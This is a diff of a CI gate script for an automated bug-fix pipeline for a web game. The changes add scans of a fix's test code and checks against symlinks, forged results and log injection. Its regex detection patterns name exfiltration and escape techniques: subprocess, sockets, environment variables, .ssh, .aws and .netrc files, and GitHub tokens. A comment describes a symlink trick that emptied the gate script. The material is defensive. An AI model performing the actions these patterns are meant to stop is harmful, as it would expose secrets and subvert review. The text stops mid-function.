@@ -20,6 +20,9 @@ plain; .github/workflows/autofix.yml runs this on it, and merges and deploys whe
 3. No added code line does what a fix to the game never needs and an attack would: talk to another host (an address that is not
    detstorebla.no), run text as code (eval, new Function, import()), read cookies, beacons, sockets, new workers, write the document.
    The error list and the feedback that the routine reads come from anyone; this is the guard against a «fix» written by them.
+   The fix's own tests are read too (steg 231, test_code): the gate runs them, outside the browser. An address of another host
+   there is a fault; the machine's environment, other programs, the net, files outside the repository, text run as code and what
+   the reading cannot see through make the fix wait for Jonas.
 4. No test goes red that is green on the working branch, and the fix's own tests are green: the tests that cover the changed files
    (COVER in tests/run.py, as `run.py changed` picks them) and the unit tests, on the PR's build. Only a test red there is run on the
    working branch's build too, to see whether it was red before the fix (20.11.2026: before, every test ran on both builds, one after
@@ -60,9 +63,18 @@ several of GitHub's machines (.github/workflows/autofix.yml, 20.11.2026):
     gate.py --kjor --tester "a b" --out f   one part: builds the PR and runs those tests (tests/run.py smoke)
     gate.py --kjor-base --plan plan.json --out f
                                             the fix's own tests on the working branch's build (the proof in 5)
+    gate.py --forbered --plan plan.json --dir art --out del-siste.json
+                                            (steg 231) the runs the decision needs that no machine has done: the unit tests, and a
+                                            red test that got no machine of its own. With --alt and no plan: everything, one
+                                            after the other (the fix alone on main). Runs the fix's code and decides nothing
+    gate.py --avgjor --rent --dir art --pr N --out gate.json
+                                            (steg 231) the decision, where no code of the fix runs: reads the fix again itself
+                                            (1-3, not the plan another job wrote), takes the tests' answers from the parts'
+                                            files and builds and runs nothing. This is what the workflow decides with
     gate.py --avgjor --plan plan.json --dir art --out gate.json
-                                            puts the parts together, runs the unit tests, a red test again and on the working
-                                            branch, and decides as the one command does; --lagre FILE keeps the results (7b)
+                                            (by hand; the workflow's decision until steg 231) puts the parts together, runs the
+                                            unit tests, a red test again and on the working branch, and decides as the one
+                                            command does; --lagre FILE keeps the results (7b)
     gate.py --selftest                      the decision (decide), the size, the risk and the check's label on made-up results
     gate.py --oppfrisk-kontroll --plan gate.json --pr N --out gate.json
                                             after the tests: the label `kontroll-ok` read again for a middels fix that waits only
@@ -76,16 +88,28 @@ on a branch from main has no pull request of its own). Without either a `middels
 
 --repo is the tree under test (default: this file's own). The workflow runs the gate from the working branch's tree and points
 --repo at the PR's: a fix cannot change the gate that judges it (20.11.2026; before, the PR's own gate.py and risiko.py ran).
+From steg 231 that holds for the files on the disk too: everything of the gate's own is loaded before anything of the fix runs,
+and the decision and the merge are taken in jobs where none of the fix's code runs (wf_tillit reads the workflow for it).
 
 Prints what it found, writes it as JSON (--out) and exits 0 when the fix may go out by itself, 3 when it is tested and ready but its
 risk waits for Jonas' click (18.11.2026), 1 when it is stopped for a fault, 2 on a fault of its own.
 """
-import argparse, glob, json, os, re, subprocess, sys, tempfile
+import argparse, datetime, glob, inspect, json, os, re, shutil, subprocess, sys, tempfile, urllib.parse
 
 ROOT = os.path.dirname(os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
-sys.path.insert(0, os.path.join(ROOT, 'tools', 'ci'))
+# Everything of the gate's own is loaded here, before anything of the fix can run (steg 231, 11.12.2026): the gate's folder lies
+# inside the work folder of the jobs that run the fix's tests, and until this step `deler` and tests/run.py were imported inside
+# the functions, after the fix's unit tests had run, so a test could have written its own copy of them first. Afterwards the
+# gate's folders are taken off the import path, so nothing that is imported later (by this file or by Python itself) is looked
+# for there. The decision itself is taken in a job where no code of the fix runs at all (--avgjor --rent)
+_egne = [os.path.join(ROOT, 'tools', 'ci'), os.path.join(ROOT, 'tools', 'regresjon'), os.path.join(ROOT, 'tests')]
+sys.path[:0] = _egne
 import risiko   # the one place the classes are (tools/ci/risiko.py)
 import faqsjekk   # the mechanics the answers to the players rest on (tools/ci/faqsjekk.py, G3)
+import deler      # the tests' measured times and how they are split (tools/regresjon/deler.py)
+import run as RUN   # the tests' lists and what covers which file (tests/run.py; the gate's own copy)
+_rot = os.path.realpath(ROOT) + os.sep
+sys.path[:] = [p for p in sys.path if p and not (os.path.realpath(p) + os.sep).startswith(_rot)]
 ALLOW = re.compile(r'^(src/js/|src/styles\.css$|tests/|docs/)')
 # real money is denied again from 18.11.2026 (Jonas: «Fjern unntaket som lar automatiske rettinger i ekte penger, Stripe og butikk
 # slippes uten godkjenning»; it was let through from 17.11.2026), and so are the save format and the cloud. risiko.py decides; DENY
@@ -108,6 +132,8 @@ BAD = [(re.compile(r'https?://(?!(www\.)?detstorebla\.no\b)', re.I), 'en adresse
        (re.compile(r'\beval\s*\(|\bnew\s+Function\b|\bFunction\s*\(\s*[\'"`]|\bimport\s*\('), 'tekst som kjøres som kode'),
        (re.compile(r'document\.cookie|sendBeacon|\bWebSocket\b|new\s+(Shared)?Worker\b|document\.write\b|\bsetTimeout\s*\(\s*[\'"`]'), 'noe en retting av spillet ikke trenger'),
        (re.compile(r'DSB_CLOUD|supabase|cloudRpc|localStorage\.clear|FEEDBACK_AGENT|service_role', re.I), 'skyen, lagringen eller nøklene')]
+# (steg 231: the core's files are also loaded by the unit tests in Node, outside the browser's walls; nothing of the game asks for Node)
+BAD.insert(3, (re.compile(r'\brequire\s*\(|\bprocess\.(?:env|binding|mainModule|dlopen|kill)\b|child_process|[\'"`]node:'), 'noe som bare virker utenfor nettleseren (Node)'))
 SKY = BAD[-1][1]   # the cloud, the save and the keys: not an attack by itself in a fix Jonas will look at, so a risk, not a fault (18.11.2026)
 REPO = ROOT        # the tree under test (--repo)
 
@@ -146,7 +172,6 @@ KONTROLL = 'kontroll-ok'   # the label of the independent check (tools/autofix/k
 
 def _t(s):
     """A GitHub time (2026-12-11T04:36:59Z) as seconds, None when it is not one."""
-    import datetime
     try: return datetime.datetime.fromisoformat(str(s).replace('Z', '+00:00')).timestamp()
     except ValueError: return None
 
@@ -184,13 +209,19 @@ def hent_kontroll(pr, repo=None):
                              'actor': (e.get('actor') or {}).get('login')} for e in ev if e.get('event') in ('labeled', 'unlabeled')]
             if len(ev) < 100: break
         commit = gh_json('repos/%s/commits/%s' % (repo, K['sha']))['commit']['committer']['date']
-        import urllib.parse
         act = gh_json('repos/%s/activity?ref=%s&per_page=100' % (repo, urllib.parse.quote('refs/heads/' + P['head']['ref'], safe='')))
         pushes = [a['timestamp'] for a in act if a.get('timestamp') and _t(a['timestamp']) is not None]
         if pushes and _t(commit) is not None: K['head_time'] = max(pushes + [commit], key=_t)
     except Exception as e:   # (any fault here is a no)
         K['why'] = 'GitHub svarte ikke på spørsmålet om %s (%s)' % (KONTROLL, str(getattr(e, 'stderr', '') or e)[:160]); return K
     K['ok'], K['why'] = kontroll_ok(K['events'], K['head_time'])
+    return K
+
+
+def annen_commit(K, head):
+    """K (hent_kontroll), with its yes taken away when the pull request's head is not the commit under test (steg 231: the gate
+    reads the fix again in the job that decides, later than the plan; a yes for a commit pushed meanwhile is not for this one)."""
+    if K.get('ok') and K.get('sha') != head: return dict(K, ok=False, why='PR-en står på en annen commit (%s) enn den porten tester (%s)' % (K.get('sha'), head))
     return K
 
 
@@ -246,6 +277,166 @@ def bad_code(line):
     return [what for rx, what in BAD if rx.search(code)] if code else []
 
 
+# ---------- the fix's own test code (steg 231, 11.12.2026) ----------
+# The gate runs the fix's tests, so what they do is read as the game's code is (until this step only src/ was read): the added
+# lines of every file under tests/. Tests run outside the browser's walls (Python and Node), so there is more to look for: the
+# net, text run as code, other programs, the machine's environment and files outside the repository. An address of another
+# host is a fault, as in src/; everything else is what the reading cannot decide, and makes the fix wait for Jonas (T_RISIKO: a
+# test may have an honest reason, and the gate cannot tell). Measured on the 677 test files of the repository 11.12.2026, read
+# as if each were new: 112 have a finding, most of them for subprocess, the environment and new Function. This is a tripwire, not a wall: Python can hide a call from any
+# pattern. The wall is that the jobs that run the fix's code hold no secret and no token that can write (autofix.yml), and that
+# the decision is taken in a job where none of it runs.
+T_DATA = ('.json', '.txt', '.md', '.csv')   # (read by a test, never run by themselves)
+T_URL = re.compile(r'https?://([^\s\'"`<>)\]]*)', re.I)
+# our own hosts, this machine, and the names kept for tests and examples (RFC 2606 and 6761), which lead nowhere
+T_VERT_OK = re.compile(r'^(?:(?:(?:www|test)\.)?detstorebla\.no|127\.0\.0\.1|localhost|(?:[a-z0-9-]+\.)*(?:test|example|invalid)|(?:[a-z0-9-]+\.)?example\.(?:com|org|net))(?=$|[:/?#])', re.I)
+T_ENV_OK = re.compile(r'os\.environ\.(?:get|setdefault)\(\s*[\'"]KYST_[A-Z0-9_]+[\'"]|os\.environ\[\s*[\'"]KYST_[A-Z0-9_]+[\'"]\s*\]|process\.env\.KYST_[A-Z0-9_]+\b')
+T_ENV = re.compile(r'\benviron\b|\bgetenv\b|process\.env\b|\bprocess\s*\[')
+T_RISIKO = [
+    # (not a fault as in src/: the tests here load the game's own files this way, new Function(readFileSync(...)) in the unit tests
+    # and eval inside the text a browser test hands to the page, so the gate cannot tell an honest one from another)
+    (re.compile(r'\beval\s*\(|(?<![.\w])exec\s*\(|(?<![.\w])compile\s*\(|__import__|\bimportlib\b|\brunpy\b|\bnew\s+Function\b|\bFunction\s*\(\s*[\'"`]'), 'tekst som kjøres som kode'),
+    (T_ENV, 'leser maskinens miljøvariabler (annet enn KYST_*)'),
+    (re.compile(r'subprocess|\bfrom\s+os\s+import\b(?!\s+path\s*$)|\bimport\s+os\s+as\b|\bos\.(?:system|popen|exec\w*|spawn\w*|fork\w*|kill\w*|startfile)\b|\.(?:system|popen)\s*\(|\bpty\b|\bctypes\b|\bcffi\b|\bmultiprocessing\b|'
+                r'child_process|worker_threads|node:(?:vm|module|cluster|process|os|inspector|repl)\b|\bprocess\.(?:binding|dlopen|kill|mainModule)\b'), 'starter et annet program eller går utenom språkets vegger'),
+    (re.compile(r'open_connection|start_server|create_connection|\b(?:from|import)\s+http\b|\burllib3?\b|\bimport\s+requests\b|\brequests\.\w+\s*\(|\bsocket\b|\bhttp\.(?:client|server)\b|\bhttpx\b|\baiohttp\b|\bftplib\b|\bsmtplib\b|\btelnetlib\b|\bxmlrpc\b|'
+                r'\bwebsockets?\b|\bparamiko\b|node:(?:net|http|https|http2|dgram|tls|dns)\b'), 'snakker med nettet utenom nettleseren'),
+    (re.compile(r'expanduser|\.home\s*\(|\bhomedir\b|[\'"`](?:~|/(?:proc|etc|home|root|var|sys|run|mnt|opt|usr|srv)(?:/|[\'"`]))|\.ssh\b|\.netrc|\.git\b|\.aws\b|\.npmrc|GITHUB_|ACTIONS_|RUNNER_|(?:\.\.[/\\]){3,}'), 'filer utenfor repoet'),
+    (re.compile(r'\bimport\s*\((?!\s*[\'"](?:node:(?:fs|path|url|assert|zlib|crypto)|\.{1,2}/)[^\'"]*[\'"]\s*\))'), 'kode som hentes inn mens testen går'),
+    (re.compile(r'\b(?:get|set|del)attr\s*\(|\bvars\s*\(|\bglobals\s*\(|\blocals\s*\(|\b__(?!file__|name__|main__|init__)\w+__\b|\bmarshal\b|\bpickle\b|\bbuiltins\b|\bsys\.modules\b|'
+                r'\bcodecs\b|\bbytes\.fromhex\b|\\x[0-9a-fA-F]{2}|\bglobalThis\s*\[|\bReflect\b|\bconstructor\s*\(|\[\s*[\'"]constructor[\'"]\s*\]'), 'noe skanningen ikke kan se gjennom'),
+]
+T_OPP2 = re.compile(r'(?:\.\.[/\\]){2,}')            # (a file right in tests/: two levels up is out of the repository)
+# (in Node a module can be named with or without «node:», so the test is the other way round: only these, and files by a relative path)
+T_NODE_MODUL = re.compile(r'(?:\bfrom\s*|\bimport\s*|\brequire\s*\(\s*)[\'"`](?!(?:node:)?(?:fs|path|url|assert|zlib|crypto)(?:/promises)?[\'"`]|\.{1,2}/)|\bcreateRequire\b|\brequire\s*\((?!\s*[\'"`])')
+T_NODE_NETT = re.compile(r'\bfetch\s*\(|XMLHttpRequest')   # (the unit tests run in Node, where fetch is the machine's own)
+
+
+def test_code(f, line):
+    """What an added line of a file under tests/ does that the gate must stop or cannot decide: [(fault, what)], fault True for
+    what is never a test's business (another host), False for what waits for Jonas. A line that is a comment
+    from its start, and the data files a test only reads (T_DATA), are left out."""
+    c = line.strip(); py = f.lower().endswith('.py')
+    # (a comment in the file's own language only: «//» starts a line of Python that divides, «#» a private field in JavaScript)
+    if not c or c.startswith('#' if py else '//') or f.lower().endswith(T_DATA): return []
+    out = []
+    for m in T_URL.finditer(c):
+        if T_VERT_OK.match(m.group(1)): continue
+        if re.match(r'[A-Za-z0-9]', m.group(1)): out.append((True, 'en adresse til en annen vert'))
+        else: out.append((False, 'en adresse som settes sammen mens testen går'))
+    for rx, what in T_RISIKO:
+        if rx.search(T_ENV_OK.sub('', c) if rx is T_ENV else c): out.append((False, what))
+    if f.count('/') == 1 and T_OPP2.search(c): out.append((False, 'filer utenfor repoet'))
+    if not py and T_NODE_NETT.search(c): out.append((False, 'snakker med nettet utenom nettleseren'))
+    if not py and T_NODE_MODUL.search(c): out.append((False, 'henter inn noe annet enn filer i repoet og Nodes fs, path, url, assert, zlib og crypto'))
+    return list(dict.fromkeys(out))
+
+
+def lagt_til(diff):
+    """The added lines of a `git diff -U0` of one file, without the «+»."""
+    out, hdr = [], True
+    for l in diff.split('\n'):
+        if l.startswith('@@'): hdr = False; continue
+        if hdr or not l.startswith('+'): continue     # (hdr: «+++ b/…» is only before the first hunk; a line of code that starts with ++ is read)
+        out.append(l[1:])
+    return out
+
+
+def skann(files, diff_of):
+    """(bad, risk) of the added code: 3 of the gate for src/, and the same reading of the fix's own tests (test_code). diff_of(f):
+    the file's -U0 diff. Comments and docs are left out: a source may be named there."""
+    bad, risk = [], []
+    for f in files:
+        if f.startswith('src/'):
+            for l in lagt_til(diff_of(f)):
+                for what in bad_code(l): (risk if what == SKY else bad).append('%s: %s: %s' % (f, what, l.strip()[:140]))
+        elif f.startswith('tests/'):
+            for l in lagt_til(diff_of(f)):
+                for fault, what in test_code(f, l):
+                    if fault: bad.append('%s: %s: %s' % (f, what, l.strip()[:140]))
+                    else: risk.append('testkoden %s: %s, og det kan ikke porten avgjøre selv: %s' % (f, what, l.strip()[:140]))
+    return bad, risk
+
+
+def lenker(raw):
+    """Why the fix is stopped for a link or a submodule (the coordinator's check of steg 231, 11.12.2026), from `git diff --raw`
+    rows: a file that is a symbolic link (mode 120000) or a submodule (160000) before or after the fix. A fix of the game never
+    needs one, and a link in the tree is how a file written beside it lands somewhere else (a committed link gate.txt that
+    pointed at the gate's own script had it emptied by the job's own redirect). A fault, not a risk to wait for."""
+    out = []
+    for l in raw:
+        m = re.match(r'^:(\d{6}) (\d{6}) \S+ \S+ \S+\t(.+)$', l)
+        if m and ({m.group(1), m.group(2)} & {'120000', '160000'}):
+            out.append('%s er en %s: det har en automatisk retting aldri' % (m.group(3), 'undermodul' if '160000' in m.groups() else 'symlenke'))
+    return out
+
+
+def ut_ok(path):
+    """'' when the gate may write its answer to path, else why not: never through a link, and never into the tree under test
+    (the fix has filled that tree; a file written there with a fixed name can be a link of the fix's)."""
+    if not path: return ''
+    a = os.path.abspath(path)
+    if os.path.islink(a): return '%s er en lenke' % path
+    r, repo = os.path.realpath(os.path.dirname(a)) + os.sep, os.path.realpath(REPO) + os.sep
+    if REPO != ROOT and r.startswith(repo): return '%s ligger inne i treet som prøves (%s)' % (path, REPO)
+    return ''
+
+
+VASK = re.compile('[\x00-\x1f\x7f-\x9f\u2028\u2029\ud800-\udfff]')
+
+
+def vask(x, n=None):
+    """x as text on one line: line breaks, control characters and lone surrogates made spaces (the coordinator's second check
+    of steg 231). The gate's reasons carry text that the fix's own jobs wrote (a build's error, the unit tests' last line) and
+    file names of the fix; with a line break in it such a text could write a line of its own into the gate's printout, and a
+    lone surrogate stopped the gate half way through writing its answer."""
+    t = VASK.sub(' ', x if isinstance(x, str) else str(x))
+    return t if n is None else t[:n]
+
+
+def skriv(*a):
+    sys.stdout.write(vask(' '.join(str(x) for x in a)) + '\n')
+
+
+def skriv_json(R, out):
+    """R to the file out, whole or not at all: written to a file beside it and moved into place, in plain ASCII (nothing in R can
+    stop the writing half way). A gate that falls over leaves no half answer."""
+    d = os.path.dirname(os.path.abspath(out)); fd, tmp = tempfile.mkstemp(prefix='.gate-', dir=d)
+    try:
+        with os.fdopen(fd, 'w', encoding='ascii') as f: json.dump(R, f, ensure_ascii=True, indent=1)
+        os.replace(tmp, out)
+    except BaseException:
+        try: os.remove(tmp)
+        except OSError: pass
+        raise
+
+
+def les_kode(R, sha, kjoring):
+    """The answer of a finished decision R for this commit in this run: 0 (out by itself, only with the whole proof, bevis), 3
+    (ready, waits for Jonas: no fault and a risk), 1 (stopped for a fault). Anything else is 2: not the gate's answer for this
+    commit and run, a file that is not whole, an answer that does not agree with itself."""
+    a = R.get('avgjort') if isinstance(R, dict) else None
+    if not (isinstance(a, dict) and SHA.match(sha or '') and kjoring and a.get('sha') == sha and str(a.get('kjoring')) == str(kjoring)): return 2
+    k = a.get('kode')
+    if k == 0: return 0 if bevis(R, sha, kjoring) else 2
+    if k == 3: return 3 if (R.get('klar') is True and not R.get('why') and R.get('risk') and R.get('ok') is False) else 2
+    if k == 1: return 1 if (R.get('why') and R.get('ok') is False) else 2
+    return 2
+
+
+def avgjort_linje(sha, kjoring, kode):
+    return 'AVGJORT sha=%s kjoring=%s kode=%d' % (sha, kjoring, kode)
+
+
+def bevis(R, sha, kjoring):
+    """Whether R is a decision this gate finished, for this commit, in this run, with a yes (the coordinator's check of steg 231):
+    the workflow merges on this and not on an exit code. A gate that never ran (its script emptied, say) exits 0 and writes
+    nothing; an answer laid there by someone else does not know the run."""
+    a = R.get('avgjort') if isinstance(R, dict) else None
+    return bool(isinstance(a, dict) and SHA.match(sha or '') and kjoring and a.get('sha') == sha and str(a.get('kjoring')) == str(kjoring)
+                and a.get('kode') == 0 and R.get('ok') is True and not R.get('why') and not R.get('risk'))
+
+
 def unit_own_any(files):
     return any(f.startswith('tests/unit/') and f != 'tests/unit/run.mjs' for f in files)
 
@@ -263,7 +454,6 @@ def unlisted(names):
     """The tests in none of tests/run.py's lists: a fix's new test (it cannot add it to run.py, DENY). run.py would run it as one that
     does not look at 3D (KYST_LITE=1, the game with #no3d), and a test of the 3D view then never draws a frame and is red with the fix
     and without it (kartminne in #158, 20.11.2026). They run as their author ran them: with 3D (run.py --3d)."""
-    sys.path.insert(0, os.path.join(ROOT, 'tests')); import run as RUN
     known = set(RUN.D3) | set(RUN.LITE) | set(RUN.SOLO) | set(RUN.DRAWS3D)
     return [n for n in names if n not in known]
 
@@ -355,6 +545,7 @@ def check(base, kontroll=None, pr=None):
     for f in files:
         if not ALLOW.match(f) or DENY.match(f): R['risk'].append('filen %s er ikke en automatisk retting får endre' % f)
     if not files: R['why'].append('ingen endringer')
+    R['why'] += lenker(git('diff', '--raw', '--no-renames', mb, 'HEAD').split('\n'))
     # 2. the size (the screenshots apart, shot_ok)
     added = set(f for f in git('diff', '--name-only', '--no-renames', '--diff-filter=A', mb, 'HEAD').split('\n') if f)
     R['lines'], R['shots'], bad_shots = size_of(git('diff', '--numstat', '--no-renames', mb, 'HEAD').split('\n'), added, shot_ok)
@@ -366,7 +557,8 @@ def check(base, kontroll=None, pr=None):
         if len(p) == 3 and p[1] != '0': R['why'].append('testen %s har fått linjer fjernet (%s)' % (p[2], p[1]))
     # the risk class with the size: lav and small, or middels within its budget with the check's yes (G2); GitHub is asked only when
     # the answer hangs on it
-    if rk['klasse'] == risiko.MIDDELS and kontroll is None and pr and middels_on() and rk['budsjett']['ok']: kontroll = hent_kontroll(pr)
+    if rk['klasse'] == risiko.MIDDELS and kontroll is None and pr and middels_on() and rk['budsjett']['ok']:
+        kontroll = annen_commit(hent_kontroll(pr), git('rev-parse', 'HEAD').strip())
     R['kontroll'] = kontroll
     R['risk'] = risk_of(rk, R['lines'], len(files), kontroll, middels_on()) + R['risk']
     # the FAQ follows the mechanics (G3): read from the gate's own tree (ROOT), the diff from the tree under test
@@ -375,16 +567,11 @@ def check(base, kontroll=None, pr=None):
     R['faq'] = faq_risk(files, faq, {f: git('diff', '-U0', '--no-renames', mb, 'HEAD', '--', f) for f in files if f in faqsjekk.MEKANIKK})
     R['risk'] += R['faq']
     # 3. what the added code does (comments and docs are left out: a source may be named there)
-    for f in files:
-        if not f.startswith('src/'): continue
-        hdr = True
-        for l in git('diff', '-U0', '--no-renames', mb, 'HEAD', '--', f).split('\n'):
-            if l.startswith('@@'): hdr = False; continue
-            if hdr or not l.startswith('+'): continue     # (hdr: «+++ b/…» is only before the first hunk; a line of code that starts with ++ is read)
-            for what in bad_code(l[1:]): (R['risk'] if what == SKY else R['bad']).append('%s: %s: %s' % (f, what, l[1:].strip()[:140]))
+    # (steg 231: and what the fix's own tests do, test_code; the gate runs them)
+    R['bad'], funn = skann(files, lambda f: git('diff', '-U0', '--no-renames', mb, 'HEAD', '--', f))
+    R['risk'] += funn[:12]
     if R['bad']: R['why'].append('kode som ikke hører hjemme i en automatisk retting (%d linjer)' % len(R['bad']))
     # the tests that cover the change (the gate's own copy of COVER; the fix cannot change tests/run.py, DENY), and the fix's own
-    sys.path.insert(0, os.path.join(ROOT, 'tests')); import run as RUN
     names = []
     for f in files:
         if f in RUN.COVER: names += RUN.COVER[f]
@@ -404,7 +591,6 @@ def check(base, kontroll=None, pr=None):
 
 def split(R):
     """The machines for the PR's tests (tools/regresjon/deler.py fordel), and one for the fix's own on the working branch."""
-    sys.path.insert(0, os.path.join(ROOT, 'tools', 'regresjon')); import deler
     t = R['tests']; parts = []
     names, base = mangler(R, R.get('lagret'))   # (7b: what the kept results answer is not run again)
     for i, p in enumerate(deler.fordel(names, DELER)): parts.append({'navn': 'pr-%d' % (i + 1), 'tester': ' '.join(p), 'base': 'nei'})
@@ -565,6 +751,92 @@ class Base:
         subprocess.run(['git', 'worktree', 'remove', '--force', self.dir], cwd=REPO, capture_output=True)
 
 
+def les_deler(R, d):
+    """The parts' answers in the folder d: (the PR's tests, the working branch's, the unit tests there, the builds that failed,
+    the red tests run again, the unit tests on the PR or None, the working branch's commits the parts ran on). The files are
+    written on machines where the fix's own code has run, so they are read as what they are, claims about tests (steg 231):
+    an answer that is not OK, FEIL or LES is no answer, and nothing else in a file is looked at. The file of the last job
+    (--forbered, 'siste') goes over the others: it has every run again the decision asks for, in the decision's own order."""
+    mine, base, ub, errs, pre, u, sh = {}, {}, None, [], {}, None, set()
+    svar = lambda x: {vask(k, 80): v for k, v in x.items() if v in SVAR} if isinstance(x, dict) else {}
+    # 7b: the kept results of the same commit first; what a machine has run now goes over them
+    L = R.get('lagret') or {}
+    mine.update(L.get('pr') or {}); base.update(L.get('base_res') or {}); ub = L.get('unit_base')
+    X = []
+    for f in sorted(glob.glob(os.path.join(d or '', '**', 'del-*.json'), recursive=True)) if d else []:
+        try: x = json.load(open(f, encoding='utf-8'))
+        except (OSError, ValueError): x = None
+        if not isinstance(x, dict): errs.append('en del av testene skrev et svar som ikke kan leses (%s)' % os.path.basename(f)); continue
+        X.append(x)
+    for x in sorted(X, key=lambda x: x.get('siste') is True):
+        if x.get('bygg'): errs.append(vask(x['bygg'], 300))
+        mine.update(svar(x.get('pr'))); base.update(svar(x.get('base')))
+        for n, v in (x.get('igjen') if isinstance(x.get('igjen'), dict) else {}).items():
+            if isinstance(v, dict): pre[vask(n, 80)] = {'base': v.get('base') if v.get('base') in SVAR else None, 'retry': [r if r in SVAR else None for r in (v.get('retry') if isinstance(v.get('retry'), list) else [])][:RETRY]}
+        if x.get('unit_base') in (True, False): ub = x['unit_base']
+        if isinstance(x.get('unit'), list) and len(x['unit']) == 2 and isinstance(x['unit'][0], bool): u = (x['unit'][0], vask(x['unit'][1], 200))
+        if isinstance(x.get('base_sha'), str): sh.add(x['base_sha'])
+    return mine, base, ub, errs, pre, u, sh
+
+
+def forbered(R, d, base_ref, alt=False):
+    """Every run the decision needs that no machine has done yet, as one more part's file (steg 231): the unit tests on the PR,
+    and a red test that got no machine of its own (more than IGJEN_MAKS, or its machine did not finish). alt: everything, one
+    test after the other, as the one command does (the fix alone on main): the build, the tests, the fix's own on the base.
+    Runs the fix's code, so it decides nothing: the decision is taken afterwards, where none of that code runs (avgjor_rent),
+    from what is written here. The runs are found by letting decide() ask for them and writing down each answer."""
+    out = {'siste': True, 'pr': {}, 'base': {}, 'igjen': {}}
+    if R['why']: return out
+    t = R['tests']; mine, base, ub, errs, pre, u, sh = les_deler(R, d)
+    B = Base(base_ref, t['own']); built = {'pr': False, 'err': ''}; rec = out['igjen']
+    def bygg():
+        if not built['pr']: built['pr'] = True; built['err'] = build(REPO)
+        if built['err']: out['bygg'] = built['err']
+        return not built['err']
+    q = {n: list(v.get('retry') or []) for n, v in pre.items()}
+    def run_pr(ns):
+        if all(q.get(n) for n in ns): r = {n: q[n].pop(0) for n in ns}
+        else: r = run_tests(REPO, ns)[0] if bygg() else {}
+        for n in ns: rec.setdefault(n, {'base': None, 'retry': []})['retry'].append(r.get(n))
+        return r
+    def run_base(ns):
+        if all(n in pre and pre[n].get('base') is not None for n in ns): r = {n: pre[n]['base'] for n in ns}
+        else: r = B.run(ns)
+        for n in ns: rec.setdefault(n, {'base': None, 'retry': []})['base'] = r.get(n)
+        return r
+    try:
+        if alt:
+            if bygg():
+                out['pr'] = run_tests(REPO, [n for n in t['names'] if n not in mine])[0]; mine.update(out['pr'])
+            out['base'] = B.run([n for n in t['own_names'] if n not in base]); base.update(out['base'])
+            if t['unit_own'] and ub is None: ub = B.unit(); out['unit_base'] = ub
+            if B.err: out['bygg_base'] = B.err
+        if errs or out.get('bygg'): R['why'].append('bygget feiler')
+        u = unit(REPO); out['unit'] = [u[0], u[1]]
+        decide(R, mine, base, run_pr, run_base, u, ub, cost_fn())
+    finally: B.close()
+    return out
+
+
+def avgjor_rent(R, d):
+    """The decision from the parts' answers alone (steg 231): nothing is built and no test runs here, so this is taken in a job
+    where no code of the fix runs. R is this job's own check() of the fix, not the plan another job wrote. A run the decision
+    asks for that no part has, is no answer, and that is a fault: the fix is stopped, never waved through."""
+    mine, base, ub, errs, pre, u, sh = les_deler(R, d)
+    if errs: R['why'].append('bygget feiler: ' + errs[0])
+    q = {n: list(v.get('retry') or []) for n, v in pre.items()}; uten = []
+    def run_pr(ns):
+        if all(q.get(n) for n in ns): return {n: q[n].pop(0) for n in ns}
+        uten.extend(n for n in ns if n not in uten); return {}
+    def run_base(ns):
+        return {n: pre[n]['base'] for n in ns if n in pre and pre[n].get('base') is not None}
+    if u is None: u = (False, 'ingen del har svaret fra enhetstestene (jobben som kjører dem, ble ikke ferdig)')
+    decide(R, mine, base, run_pr, run_base, u, ub, cost_fn())
+    R['tests']['igjen'] = pre
+    if uten: R['why'].append('ikke kjørt igjen av noen maskin, så de har ikke noe svar: ' + ', '.join(uten))
+    return R
+
+
 IGJEN_MAKS = 6   # at most this many red tests are run again on machines of their own (the workflow's «igjen»); the rest, in the decision
 
 
@@ -626,8 +898,17 @@ def decide(R, mine, base, run_pr, run_base, unit_ok, unit_base=None, cost=None):
 
 
 def finish(R, out, no_tests=False):
+    print = skriv   # (every line of the answer is washed: the reasons carry text from the parts' files and file names of the fix)
     R['ok'] = not R['why'] and not R['risk']
     R['klar'] = not R['why'] and bool(R['risk'])        # ready for Jonas' click: no fault, only the risk
+    # the proof that this is a finished decision (bevis): the commit under test, the run, and the answer, in the file. The file is
+    # written first and whole (skriv_json), before a line is printed: the workflow takes the answer from it (--les), never from
+    # the printout and never from the exit code
+    kode = 0 if R['ok'] else 3 if R['klar'] else 1
+    try: sha = git('rev-parse', 'HEAD').strip()
+    except (subprocess.CalledProcessError, OSError): sha = ''
+    R['avgjort'] = {'sha': sha, 'kjoring': os.environ.get('GITHUB_RUN_ID') or '', 'kode': kode}
+    if out: skriv_json(R, out)
     if R['ok'] and R['risiko']['klasse'] == risiko.MIDDELS: print('SLIPPES UT: middels risiko innenfor budsjettet, med ja fra kontrollen etter siste commit; filene, koden og testene holder')
     elif R['ok']: print('SLIPPES UT: risikoen, filene, størrelsen, koden og testene holder')
     elif R['klar']: print('KLAR, VENTER PÅ JONAS: %s (%s)' % ('; '.join(R['risk']), 'testene ikke kjørt' if no_tests else 'filene, koden og testene holder'))
@@ -646,14 +927,233 @@ def finish(R, out, no_tests=False):
     if t.get('bevis'): print('bevis (rød uten rettingen, grønn med):', ', '.join(t['bevis']))
     # (last, so it is in the three lines the workflow's comment on a merged fix shows)
     if t.get('d3_ute') and R['ok']: print(d3)
-    if out: json.dump(R, open(out, 'w'), ensure_ascii=False, indent=1)
-    sys.exit(0 if R['ok'] else 3 if R['klar'] else 1)
+    print(avgjort_linje(sha, R['avgjort']['kjoring'], kode))   # (for the reader; the workflow takes the answer from the file, --les)
+    sys.stdout.flush(); sys.exit(kode)
 
 
 def cost_fn():
-    sys.path.insert(0, os.path.join(ROOT, 'tools', 'regresjon')); import deler
     tt = deler.tider()
     return lambda n: deler.tid(n, tt)
+
+
+def _kuttet(*a, **k): raise AssertionError('avgjørelsen prøvde å bygge eller kjøre noe')
+
+
+def _to_jobber(names, own, mine, base_known, pr_again, base_more, unit_ok, unit_base, unit_own, css, alt):
+    """(why, risk, bevis) of a made-up fix taken through forbered() and then avgjor_rent(), for the selftest."""
+    R0 = lambda: {'why': [], 'risk': [], 'risiko': {'klasse': risiko.LAV, 'css_tekst': css},
+                  'tests': {'names': list(names), 'own_names': list(own), 'own': ['tests/%s.py' % x for x in own], 'unit_own': unit_own}}
+    d = tempfile.mkdtemp(prefix='gate-jobber-'); pa = {k: list(v) for k, v in pr_again.items()}; forst = {'pr': alt, 'base': alt}
+    def skriv(navn, x): json.dump(x, open(os.path.join(d, navn), 'w', encoding='utf-8'))
+    if not alt:
